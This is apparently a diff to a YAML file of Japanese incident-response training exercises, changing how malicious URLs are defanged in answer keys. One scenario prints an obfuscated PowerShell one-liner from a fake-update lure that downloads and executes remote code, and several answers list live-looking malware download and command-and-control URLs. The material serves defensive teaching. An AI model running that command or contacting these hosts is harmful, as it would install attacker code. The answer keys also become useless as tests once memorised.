@@ -215,7 +215,7 @@ exercises:
       - id: q6
         type: short
         prompt: ファイルのダウンロード先 URL
-        answer: hxxp://news-medias[.]ru/report.exe
+        answer: http[:]//news-medias[.]ru/report.exe
         auto_grade: true
         pattern:
           - '(?=.*news-medias\.ru/report\.exe).*'
@@ -301,7 +301,7 @@ exercises:
       - id: q4
         type: short
         prompt: ファイルダウンロード先の URL
-        answer: hxxp://actividades.laforetlanguages[.]com/wp-admin/BlkdOKDXL/
+        answer: http[:]//actividades.laforetlanguages[.]com/wp-admin/BlkdOKDXL/
         auto_grade: true
         pattern:
           - '(?=.*actividades\.laforetlanguages\.com/wp-admin/blkdokdxl).*'
@@ -1084,8 +1084,8 @@ exercises:
         type: long
         prompt: マルウェアの通信先を確認してください
         answer: |
-          hxxps://diggin-fzbvcfcyagemchbq.z01.azurefd[.]net/restore/how/3RG4G5T87
-          hxxps://diggin-fzbvcfcyagemchbq.z01.azurefd[.]net/pages/404.html
+          https[:]//diggin-fzbvcfcyagemchbq.z01.azurefd[.]net/restore/how/3RG4G5T87
+          https[:]//diggin-fzbvcfcyagemchbq.z01.azurefd[.]net/pages/404.html
         auto_grade: false
       - id: q3
         type: long
@@ -1360,7 +1360,7 @@ exercises:
       組織内のユーザから、Web サイトを閲覧中に意図しないソフトウェアのアップデートを促す画面が表示され、その指示に従い操作を行ってしまったとの報告がありました。
       当該サイトを調査して、同一の被害が発生しないよう対策を行うための情報を収集してください。
       [当該サイトでクリップボードにコピーされたコード（BASE64 復号後）]
-      powershell -wind mi $r='dow yourfi';.'iex'(&($r[9]+$r[2]+$r[7]) hxxps://kjarz[.]com/j.txt).Content
+      powershell -wind mi $r='dow yourfi';.'iex'(&($r[9]+$r[2]+$r[7]) https[:]//kjarz[.]com/j.txt).Content
       [調査対象]
       kjarz[.]com
       ※ 調査時は [] を削除してください
@@ -1404,7 +1404,7 @@ exercises:
       - id: q5
         type: short
         prompt: Q5. Q4 のファイルが実行された場合にアクセスする可能性がある URL を解答してください
-        answer: hxxps://kjarz[.]com/BMUAUFKZ.msi
+        answer: https[:]//kjarz[.]com/BMUAUFKZ.msi
         accept: ["https://kjarz.com/BMUAUFKZ.msi"]
         auto_grade: true
       - id: q6
@@ -1635,7 +1635,7 @@ exercises:
         type: short
         prompt: Q3. Q2 で回答したファイルを実行した場合の通信先を確認してください
         input_hint: '複数ある場合はカンマ（,）で区切って入力（順不同）'
-        answer: hxxp://103.77.242[.]187/JINF.pdf ／ hxxp://103.77.242[.]187/logo.png
+        answer: http[:]//103.77.242[.]187/JINF.pdf ／ http[:]//103.77.242[.]187/logo.png
         auto_grade: false
         explanation: レポートと VirusTotal（Relations、Behavior）で確認する。日本語のおとり文書 JINF.pdf は 103.77.242[.]187 から取得される
       - id: q4
